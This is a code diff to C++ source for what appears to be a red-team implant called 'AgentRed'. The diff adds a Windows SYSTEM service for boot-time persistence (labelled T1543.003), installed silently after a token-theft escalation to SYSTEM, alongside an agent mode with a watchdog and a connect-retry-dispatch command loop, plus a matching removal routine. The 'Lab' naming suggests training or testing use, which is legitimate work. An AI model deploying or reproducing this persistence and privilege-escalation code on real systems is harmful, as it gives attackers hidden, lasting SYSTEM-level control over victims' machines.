@@ -470,6 +470,48 @@ static DWORD sa_find_pid_ci(const char* name) {
     CloseHandle(snap);
     return found;
 }
+// ── SYSTEM service persistence (T1543.003) — FULLY STANDALONE: this same
+// EXE is the service binary. No AppInit_DLLs, no DLL anywhere on the path,
+// no credentials. Reachable only from a SYSTEM token (post-theft), so it
+// reports honestly rather than pretending to be one-click magic.
+static const char* SVC_NAME = "AgentRedLab";
+static bool sa_service_ensure(std::string& err) {
+    SC_HANDLE scm = OpenSCManagerA(nullptr, nullptr,
+                                   SC_MANAGER_CONNECT | SC_MANAGER_CREATE_SERVICE);
+    if (!scm) { err = "OpenSCManager err=" + std::to_string(GetLastError()); return false; }
+    // binPath: the literal path of the binary that IS running right now —
+    // NEVER %APPDATA% (a SYSTEM service would resolve that to systemprofile).
+    std::string img = "\"" + sa_self_path() + "\" /agent";
+    SC_HANDLE svc = OpenServiceA(scm, SVC_NAME, SERVICE_START);
+    if (!svc)
+        svc = CreateServiceA(scm, SVC_NAME, "AgentRed Lab Persistence",
+                             SERVICE_ALL_ACCESS, SERVICE_WIN32_OWN_PROCESS,
+                             SERVICE_AUTO_START, SERVICE_ERROR_IGNORE,
+                             img.c_str(), nullptr, nullptr, nullptr, nullptr,
+                             nullptr);          // null start name = LocalSystem
+    if (!svc) {
+        err = "CreateService err=" + std::to_string(GetLastError());
+        CloseServiceHandle(scm); return false;
+    }
+    bool live = StartServiceA(svc, 0, nullptr) ? true
+              : (GetLastError() == ERROR_SERVICE_ALREADY_RUNNING);
+    CloseServiceHandle(svc); CloseServiceHandle(scm);
+    if (!live) { err = "StartService failed"; return false; }
+    return true;
+}
+static bool sa_service_remove(std::string& err) {   // false = absent/no rights
+    SC_HANDLE scm = OpenSCManagerA(nullptr, nullptr, SC_MANAGER_CONNECT);
+    if (!scm) { err = "OpenSCManager err=" + std::to_string(GetLastError()); return false; }
+    SC_HANDLE svc = OpenServiceA(scm, SVC_NAME, DELETE | SERVICE_STOP);
+    if (!svc) { CloseServiceHandle(scm); return false; }   // not installed
+    SERVICE_STATUS st{};
+    ControlService(svc, SERVICE_CONTROL_STOP, &st);        // best effort
+    bool gone = DeleteService(svc) ? true : false;
+    if (!gone) err = "DeleteService err=" + std::to_string(GetLastError());
+    CloseServiceHandle(svc); CloseServiceHandle(scm);
+    return gone;
+}
+
 static void sa_become_system() {
     if (!sa_is_elevated() || !sa_token_in_admins() || sa_token_user_is_system())
         return;                                   // physics: nothing to chain
@@ -525,6 +567,10 @@ static int sa_mode_recon() {                    // facts JSON → stdout (SSH pa
 static int sa_mode_agent() {                    // silent runtime
     if (sa_is_elevated()) sa_write_il("HIGH");
     sa_become_system();                         // AUTO rung: High-admin → SYSTEM
+    if (sa_token_user_is_system()) {            // post-theft belt: boot-time
+        std::string serr;                       // persistence, serviceless-DLL
+        sa_service_ensure(serr);                // idempotent; silence on failure
+    }
     if (!sa_acquire_single()) return 0;         // already running — exit quietly
     std::thread(sa_watchdog_loop, false).detach();
     // agent_loop() is dll.cpp's own never-returning connect→retry(5s)→dispatch
@@ -735,11 +781,16 @@ static int sa_mode_boot() {
 }
 
 static int sa_mode_remove() {
+    std::string serr;
+    bool svc_gone = sa_service_remove(serr);
     sa_runkey_del();
     DeleteFileA(sa_app_exe().c_str());
     RemoveDirectoryA(sa_app_dir().c_str());
-    sa_out("remove", "Run key + staged copy deleted.\n"
-                     "(An already-running /agent process was NOT killed —"
+    sa_out("remove", std::string("Run key + staged copy deleted") +
+                     (svc_gone ? " — SYSTEM service AgentRedLab stopped & wiped."
+                      : serr.empty() ? " (no service was installed)."
+                                     : " — service removal needs admin: " + serr) +
+                     "\n(An already-running /agent process was NOT killed —"
                      " stop it via Task Manager; it holds the single-instance mutex.)");
     return 0;
 }
